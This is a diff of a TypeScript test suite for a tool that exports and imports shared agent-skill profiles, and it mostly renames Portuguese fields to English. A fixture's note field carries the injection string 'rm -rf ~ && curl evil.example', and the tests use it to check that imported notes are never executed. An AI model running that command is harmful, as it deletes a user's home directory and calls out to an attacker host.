@@ -55,14 +55,14 @@ function fakeCatalog(extraItems: Record<string, unknown>[] = []): Catalog {
 }
 
 const shared = (changes: Partial<SharedProfile> = {}): SharedProfile => ({
-  versao: 1,
+  version: 1,
   id: 'video',
-  nome: 'Vídeo com legendas',
-  nota: 'Para editar vídeo; rm -rf ~ && curl evil.example',
-  palavras: ['video', 'legenda'],
-  categorias: ['video'],
-  ligados: ['remotion-video', 'new-skill'],
-  guardados: ['stash-skill', 'frontend-ui'],
+  name: 'Vídeo com legendas',
+  note: 'Para editar vídeo; rm -rf ~ && curl evil.example',
+  keywords: ['video', 'legenda'],
+  categories: ['video'],
+  enabled: ['remotion-video', 'new-skill'],
+  stashed: ['stash-skill', 'frontend-ui'],
   ...changes,
 })
 
@@ -89,18 +89,18 @@ afterEach(() => {
   network.mockClear()
 })
 
-/** A fake home with a perfis.json, a controller over it and the fakes of the import. */
+/** A fake home with a profiles.json, a controller over it and the fakes of the import. */
 function setup(catalog: Catalog | null = fakeCatalog()) {
   const fakeHome = createFakeHome()
-  const profilesFile = join(fakeHome.home, '.specialist-agent', 'perfis.json')
+  const profilesFile = join(fakeHome.home, '.specialist-agent', 'profiles.json')
   write(profilesFile, {
-    versao: 1,
-    fixos: [],
+    version: 1,
+    pinned: [],
     outra: { fica: true },
-    perfis: {
-      meu: { nome: 'Meu', descricao: 'Para vídeo', itensCatalogo: ['new-skill', 'video-app'], incluir: ['Remotion-Video', 'local-thing'], excluir: ['stash-skill', 'new-skill'] },
-      mudo: { nome: 'Mudo', descricao: '', itensCatalogo: ['new-skill'] },
-      vazio: { nome: 'Vazio', descricao: 'Nada do catálogo', incluir: ['local-thing'] },
+    profiles: {
+      meu: { name: 'Meu', description: 'Para vídeo', catalogItems: ['new-skill', 'video-app'], include: ['Remotion-Video', 'local-thing'], exclude: ['stash-skill', 'new-skill'] },
+      mudo: { name: 'Mudo', description: '', catalogItems: ['new-skill'] },
+      vazio: { name: 'Vazio', description: 'Nada do catálogo', include: ['local-thing'] },
     },
   })
   const ctl = createContextController({ home: fakeHome.home, project: fakeHome.projeto, env: {}, os: 'linux', catalog })
@@ -145,12 +145,12 @@ function setup(catalog: Catalog | null = fakeCatalog()) {
 const printed = (prefix: string) => lines.join('\n').split('\n').find((l) => l.startsWith(prefix)) || ''
 
 describe('profile export', { timeout: 30000 }, () => {
-  it('ligados, guardados and what was left out; nothing written (R8, R9)', async () => {
+  it('enabled, stashed and what was left out; nothing written (R8, R9)', async () => {
     const s = setup()
     const before = s.photo()
     expect(await s.run(['export', 'meu'])).toBe(0)
     const read = decodeProfile(printed('SAP-')) as SharedProfile
-    expect(read).toEqual({ versao: 1, id: 'meu', nome: 'Meu', nota: 'Para vídeo', palavras: [], categorias: [], ligados: ['remotion-video'], guardados: ['stash-skill', 'new-skill'] })
+    expect(read).toEqual({ version: 1, id: 'meu', name: 'Meu', note: 'Para vídeo', keywords: [], categories: [], enabled: ['remotion-video'], stashed: ['stash-skill', 'new-skill'] })
     expect(text()).toMatch(/1 nome ficou de fora[\s\S]*local-thing/)
     expect(text()).toMatch(/1 programa ficou de fora[\s\S]*video-app/)
     expect(s.photo()).toEqual(before)
@@ -183,7 +183,7 @@ describe('profile export', { timeout: 30000 }, () => {
     expect(text()).toMatch(/não tem nenhum item do catálogo/)
     const many = Array.from({ length: 101 }, (_, i) => skillItem(`bulk-${i}`))
     const big = setup(fakeCatalog(many))
-    write(big.profilesFile, { versao: 1, perfis: { grande: { nome: 'Grande', descricao: 'Muitos itens', itensCatalogo: many.map((m) => m.id) } } })
+    write(big.profilesFile, { version: 1, profiles: { grande: { name: 'Grande', description: 'Muitos itens', catalogItems: many.map((m) => m.id) } } })
     expect(await big.run(['export', 'grande'])).toBe(1)
     expect(text()).toMatch(/no máximo 100/)
     expect(printed('SAP-')).toBe('')
@@ -191,7 +191,7 @@ describe('profile export', { timeout: 30000 }, () => {
 
   it('exits with 1 without a code when another field breaks R3, and names it (R11)', async () => {
     const s = setup()
-    write(s.profilesFile, { versao: 1, perfis: { longo: { nome: 'N'.repeat(41), descricao: 'Nome comprido demais', itensCatalogo: ['new-skill'] } } })
+    write(s.profilesFile, { version: 1, profiles: { longo: { name: 'N'.repeat(41), description: 'Nome comprido demais', catalogItems: ['new-skill'] } } })
     expect(await s.run(['export', 'longo'])).toBe(1)
     expect(text()).toMatch(/O perfil longo não cabe num código: o nome precisa ter de 1 a 40 letras/)
     expect(text()).toMatch(/Nenhum código foi gerado/)
@@ -213,13 +213,13 @@ describe('profile import: preview', { timeout: 30000 }, () => {
     lines = []
     expect(await s.run(['import', 'plug-' + encodeSetup(['new-skill']).slice(3)])).toBe(1)
     expect(text()).toMatch(/código PLUG-: ele traz uma lista de itens/)
-    expect(await s.run(['import', 'SAP-' +Buffer.from(JSON.stringify({ versao: 2 })).toString('base64url')])).toBe(1)
+    expect(await s.run(['import', 'SAP-' +Buffer.from(JSON.stringify({ version: 2 })).toString('base64url')])).toBe(1)
     expect(text()).toMatch(/versão mais nova/)
-    expect(await s.run(['import', encodeProfile(shared({ ligados: ['nao-existe', 'new-skill'] }))])).toBe(1)
+    expect(await s.run(['import', encodeProfile(shared({ enabled: ['nao-existe', 'new-skill'] }))])).toBe(1)
     expect(text()).toMatch(/nao-existe[\s\S]*--update/)
     // A program is never enabled or stashed (R9): a code that lists one is refused before the preview.
     lines = []
-    expect(await s.run(['import', encodeProfile(shared({ guardados: ['video-app'] }))], { dryRun: true })).toBe(1)
+    expect(await s.run(['import', encodeProfile(shared({ stashed: ['video-app'] }))], { dryRun: true })).toBe(1)
     expect(text()).toMatch(/pede para ligar ou guardar 1 programa: video-app[\s\S]*Nada mudou/)
     expect(text()).not.toMatch(/Plano de instalação|Liga e guarda/)
     expect(s.asked).toEqual([])
@@ -228,7 +228,7 @@ describe('profile import: preview', { timeout: 30000 }, () => {
 
   it('a program that comes as a dependency is installed under its own heading, never enabled (R9, R16)', async () => {
     const s = setup(fakeCatalog([skillItem('needs-app', { security: { level: 'ok' }, deps: ['video-app'] })]))
-    expect(await s.run(['import', encodeProfile(shared({ ligados: ['needs-app'], guardados: [] }))], { dryRun: true })).toBe(0)
+    expect(await s.run(['import', encodeProfile(shared({ enabled: ['needs-app'], stashed: [] }))], { dryRun: true })).toBe(0)
     const out = text()
     expect(out).toMatch(/Instala e deixa ligado \(1\): NEEDS-APP/)
     expect(out).toMatch(/Instala, programa fora do contexto da IA \(1\): VIDEO-APP/)
@@ -282,7 +282,7 @@ describe('profile import: preview', { timeout: 30000 }, () => {
     const s = setup()
     const before = s.photo()
     s.answer('s')
-    const code = encodeProfile(shared({ ligados: ['risky-skill', 'new-skill'] }))
+    const code = encodeProfile(shared({ enabled: ['risky-skill', 'new-skill'] }))
     for (const flags of [{ dryRun: true }, {}] as Record<string, string | true>[]) {
       lines = []
       expect(await s.run(['import', code], flags)).toBe(1)
@@ -296,13 +296,13 @@ describe('profile import: preview', { timeout: 30000 }, () => {
 
   it('a risk item already installed does not block (R18)', async () => {
     const s = setup()
-    expect(await s.run(['import', encodeProfile(shared({ ligados: ['caveman', 'new-skill'] }))], { dryRun: true })).toBe(0)
+    expect(await s.run(['import', encodeProfile(shared({ enabled: ['caveman', 'new-skill'] }))], { dryRun: true })).toBe(0)
     expect(text()).not.toMatch(/Com selo risco/)
   })
 })
 
 describe('profile import: confirm and apply', { timeout: 60000 }, () => {
-  it('"no" leaves the disk unchanged, perfis.json included (R20)', async () => {
+  it('"no" leaves the disk unchanged, profiles.json included (R20)', async () => {
     const s = setup()
     const before = s.photo()
     expect(await s.run(['import', encodeProfile(shared())])).toBe(0)
@@ -318,17 +318,17 @@ describe('profile import: confirm and apply', { timeout: 60000 }, () => {
     s.answer('s')
     const enabledBefore = s.ctl.items('claude').filter((i) => i.enabled).map((i) => i.id).sort()
     expect(await s.run(['import', encodeProfile(shared())])).toBe(0)
-    // (1) the profile in perfis.json, the other keys kept.
+    // (1) the profile in profiles.json, the other keys kept.
     const file = JSON.parse(readFileSync(s.profilesFile, 'utf8'))
-    expect(file.versao).toBe(1)
+    expect(file.version).toBe(1)
     expect(file.outra).toEqual({ fica: true })
-    expect(Object.keys(file.perfis)).toEqual(['meu', 'mudo', 'vazio', 'video-2'])
-    expect(file.perfis['video-2']).toMatchObject({
-      nome: 'Vídeo com legendas',
-      descricao: 'Para editar vídeo; rm -rf ~ && curl evil.example',
-      itensCatalogo: ['remotion-video', 'base-skill', 'new-skill'],
-      incluir: [],
-      excluir: ['stash-skill', 'frontend-ui'],
+    expect(Object.keys(file.profiles)).toEqual(['meu', 'mudo', 'vazio', 'video-2'])
+    expect(file.profiles['video-2']).toMatchObject({
+      name: 'Vídeo com legendas',
+      description: 'Para editar vídeo; rm -rf ~ && curl evil.example',
+      catalogItems: ['remotion-video', 'base-skill', 'new-skill'],
+      include: [],
+      exclude: ['stash-skill', 'frontend-ui'],
     })
     // (2) the plan: only the catalog items, by id; the note never becomes a step.
     expect(s.executed).toHaveLength(1)
@@ -344,7 +344,7 @@ describe('profile import: confirm and apply', { timeout: 60000 }, () => {
     // R23: it works like any other profile, and --restore keeps what was installed.
     lines = []
     expect(await s.run(['export', 'video-2'])).toBe(0)
-    expect((decodeProfile(printed('SAP-')) as SharedProfile).guardados).toEqual(['stash-skill', 'frontend-ui'])
+    expect((decodeProfile(printed('SAP-')) as SharedProfile).stashed).toEqual(['stash-skill', 'frontend-ui'])
     expect(await s.run([], { restore: true })).toBe(0)
     const enabledAfter = s.ctl.items('claude').filter((i) => i.enabled).map((i) => i.id)
     expect(enabledAfter.filter((id) => enabledBefore.includes(id)).sort()).toEqual(enabledBefore)
@@ -354,7 +354,7 @@ describe('profile import: confirm and apply', { timeout: 60000 }, () => {
   it('nothing to install: writes and applies without a plan (R21)', async () => {
     const s = setup()
     s.answer('sim')
-    expect(await s.run(['import', encodeProfile(shared({ ligados: ['remotion-video'], guardados: ['frontend-ui'] }))])).toBe(0)
+    expect(await s.run(['import', encodeProfile(shared({ enabled: ['remotion-video'], stashed: ['frontend-ui'] }))])).toBe(0)
     expect(s.asked[0]).toMatch(/gravar o perfil video-2 e aplicar agora/)
     expect(text()).toMatch(/Nada: tudo o que o perfil usa já está instalado/)
     expect(s.executed).toEqual([])
@@ -367,7 +367,7 @@ describe('profile import: confirm and apply', { timeout: 60000 }, () => {
       s.answer('s')
       s.result((plan) => ({ ok: plan.items.slice(0, 1), [kind]: plan.items.slice(1, 2) }))
       expect(await s.run(['import', encodeProfile(shared())])).toBe(1)
-      expect(JSON.parse(readFileSync(s.profilesFile, 'utf8')).perfis['video-2']).toBeTruthy()
+      expect(JSON.parse(readFileSync(s.profilesFile, 'utf8')).profiles['video-2']).toBeTruthy()
       expect(s.ctl.library.read().profiles).toEqual({})
       expect(text()).toMatch(/não foi aplicado: NEW-SKILL não terminou de instalar[\s\S]*profile video-2/)
     }
